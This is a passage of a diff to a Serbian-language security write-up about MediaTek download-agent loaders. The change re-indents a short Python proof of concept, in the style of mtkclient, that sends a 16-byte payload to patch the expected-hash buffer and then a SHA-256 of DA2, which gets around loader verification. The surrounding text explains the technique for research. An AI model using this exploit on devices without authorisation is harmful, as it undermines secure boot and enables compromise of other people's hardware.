@@ -23,13 +23,13 @@ Kod pogođenih loadera, neproverena adresa i veličina mogu napadaču da obezbed
 ## Minimalni PoC obrazac (u stilu mtkclient-a)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - 16-bajtni `payload` reprodukuje blob uočen u workflow-u plaćenog alata i koji je objavljena implementacija koristila za patch-ovanje bafera očekivanog hash-a. Specifičan je za loader i nije prenosivi patch hash slota za svaki SoC ili DA.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` šalje sirove bajtove (ne hex), kako bi DA1 mogao da ih uporedi sa patch-ovanim baferom.
